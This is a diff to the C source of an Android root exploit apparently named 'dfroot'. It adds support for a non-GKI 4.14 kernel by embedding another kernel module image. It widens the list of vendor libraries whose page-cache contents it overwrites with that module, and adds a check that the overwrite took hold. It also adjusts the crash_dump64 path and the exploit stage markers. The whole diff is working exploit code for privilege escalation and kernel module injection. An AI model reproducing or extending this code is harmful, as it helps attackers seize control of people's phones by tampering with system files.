@@ -19,7 +19,7 @@
 
 #define eos(s) (s + strlen(s))
 
-static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
+static char kCrashDump[128] = "/apex/com.android.runtime/bin/crash_dump64";
 static char    *libcxx_ko_target;
 
 static int      g_encap_port;
@@ -260,6 +260,8 @@ asm(
     "dfroot_ko_16_6_12_start:\n.incbin \"ko/dfroot-android16-6.12.ko\"\ndfroot_ko_16_6_12_end:\n"
     ".global dfroot_ko_17_6_18_start\n.global dfroot_ko_17_6_18_end\n"
     "dfroot_ko_17_6_18_start:\n.incbin \"ko/dfroot-android17-6.18.ko\"\ndfroot_ko_17_6_18_end:\n"
+    ".global dfroot_ko_nongki_4_14_start\n.global dfroot_ko_nongki_4_14_end\n"
+    "dfroot_ko_nongki_4_14_start:\n.incbin \"ko/dfroot-nongki-4.14.113-21183318.ko\"\ndfroot_ko_nongki_4_14_end:\n"
 );
 
 asm(
@@ -276,6 +278,7 @@ extern char dfroot_ko_14_6_1_start[],  dfroot_ko_14_6_1_end[];
 extern char dfroot_ko_15_6_6_start[],  dfroot_ko_15_6_6_end[];
 extern char dfroot_ko_16_6_12_start[], dfroot_ko_16_6_12_end[];
 extern char dfroot_ko_17_6_18_start[], dfroot_ko_17_6_18_end[];
+extern char dfroot_ko_nongki_4_14_start[], dfroot_ko_nongki_4_14_end[];
 extern char splice_helper_start[], splice_helper_end[];
 
 struct KoImage { int android_release, kver_major, kver_minor; const char *start, *end; };
@@ -361,21 +364,55 @@ static int patch_helper(void) {
 
 static int patch_ko(void) {
     int andr = 0, major = 0, minor = 0;
-    if (read_device_versions(&andr, &major, &minor) != 0) {
-        printf("Can't parse kernel version - Non-GKI device? (unsupported)\n"); return 1;
+    struct utsname u;
+    const struct KoImage *ko = NULL;
+    static const struct KoImage non_gki = {0, 4, 14,
+        dfroot_ko_nongki_4_14_start, dfroot_ko_nongki_4_14_end};
+    if (uname(&u) == 0 && strstr(u.release, "4.14.113-21183318")) {
+        ko = &non_gki;
+        printf("Using non-GKI dfroot.ko for %s\n", u.release);
+    } else {
+        if (read_device_versions(&andr, &major, &minor) != 0) {
+            printf("Can't parse kernel version - Non-GKI device? (unsupported)\n"); return 1;
+        }
+        ko = select_ko_image(andr, major, minor);
+        if (!ko) {
+            printf("Unsupported kernel %d.%d android %d\n", major, minor, andr); return 1;
+        }
+        printf("Using KMI: android%d-%d.%d\n",
+                 ko->android_release, ko->kver_major, ko->kver_minor);
     }
-    const struct KoImage *ko = select_ko_image(andr, major, minor);
-    if (!ko) {
-        printf("Unsupported kernel %d.%d android %d\n", major, minor, andr); return 1;
-    }
-    printf("Using KMI: android%d-%d.%d\n",
-             ko->android_release, ko->kver_major, ko->kver_minor);
 
     size_t len;
     char *buf = pad16(ko->start, (size_t)(ko->end - ko->start), &len);
     if (!buf) { printf("patch: %s - pad16 alloc failed\n", libcxx_ko_target); return -1; }
     printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
     int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
+    if (ret == 0) {
+        /* Verify the page-cache content really holds the module image. */
+        static const size_t offs[3] = {0, 0, 0};
+        size_t check_offs[3] = {0, len / 2 & ~(size_t)15, len - 16};
+        (void)offs;
+        int bad = 0;
+        for (int ci = 0; ci < 3; ci++) {
+            uint8_t got[16], want[16];
+            /* Compare against the zero-padded image actually written; reading
+             * 16 bytes from ko->start at len-16 would run past the incbin end
+             * when the module size is not a multiple of 16. */
+            memcpy(want, buf + check_offs[ci], 16);
+            if (read_vendor_content((off_t)check_offs[ci], got) != 0) {
+                printf("verify[%zu]: read failed\n", check_offs[ci]); bad = 1; continue;
+            }
+            if (memcmp(got, want, 16) != 0) {
+                printf("verify[%zu]: MISMATCH got=%02x%02x%02x%02x want=%02x%02x%02x%02x\n",
+                       check_offs[ci], got[0], got[1], got[2], got[3], want[0], want[1], want[2], want[3]);
+                bad = 1;
+            } else {
+                printf("verify[%zu]: OK (%02x %02x %02x %02x)\n", check_offs[ci], got[0], got[1], got[2], got[3]);
+            }
+        }
+        if (bad) { free(buf); printf("patch: %s verification FAILED\n", libcxx_ko_target); return -1; }
+    }
     free(buf);
     if (ret) printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
     return ret;
@@ -472,8 +509,12 @@ static int createOrphanProcess(void) {
 static const char *detect_ko_target(void) {
     static const char *const candidates[] = {
         "/vendor/lib64/libbinderdebug.so",
-        "/vendor/lib64/libstagefrighthw.so",
         "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
+        "/vendor/lib64/libarcsoft_super_night_raw.so",
+        "/vendor/lib64/libremosaiclib_s5kgm2.so",
+        "/vendor/lib64/libcodec2_soft_eac3dec.so",
+        "/vendor/lib64/libcodec2_soft_ac4dec.so",
+        "/vendor/lib64/libstagefrighthw.so",
     };
     for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
         if (access(candidates[i], F_OK) == 0)
@@ -525,6 +566,13 @@ static int setup(int argc, char **argv) {
     g_seq         = 1;
     memcpy(g_aes_key, aes_key, 32);
 
+    /* Non-GKI Android 11 keeps crash_dump64 under /system/bin (no Runtime APEX). */
+    if (access("/apex/com.android.runtime/bin/crash_dump64", X_OK) != 0 &&
+        access("/system/bin/crash_dump64", X_OK) == 0) {
+        snprintf(kCrashDump, sizeof(kCrashDump), "/system/bin/crash_dump64");
+        printf("using non-APEX crash_dump64: %s\n", kCrashDump);
+    }
+
     const char *ko_target = detect_ko_target();
     libcxx_ko_target = libcxx_data + libcxx_ko_target_off;
     strncpy(libcxx_ko_target, ko_target, 63);
@@ -567,7 +615,7 @@ static int exploit(void) {
         const char *msg;
         int         rc;
     } markers[] = {
-        { "/dev/df",    "libc++: loading custom module",                    -1 },
+        { "/dev/dfg3",   "libc++: loading custom module",                    -1 },
         { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
         { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
         { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
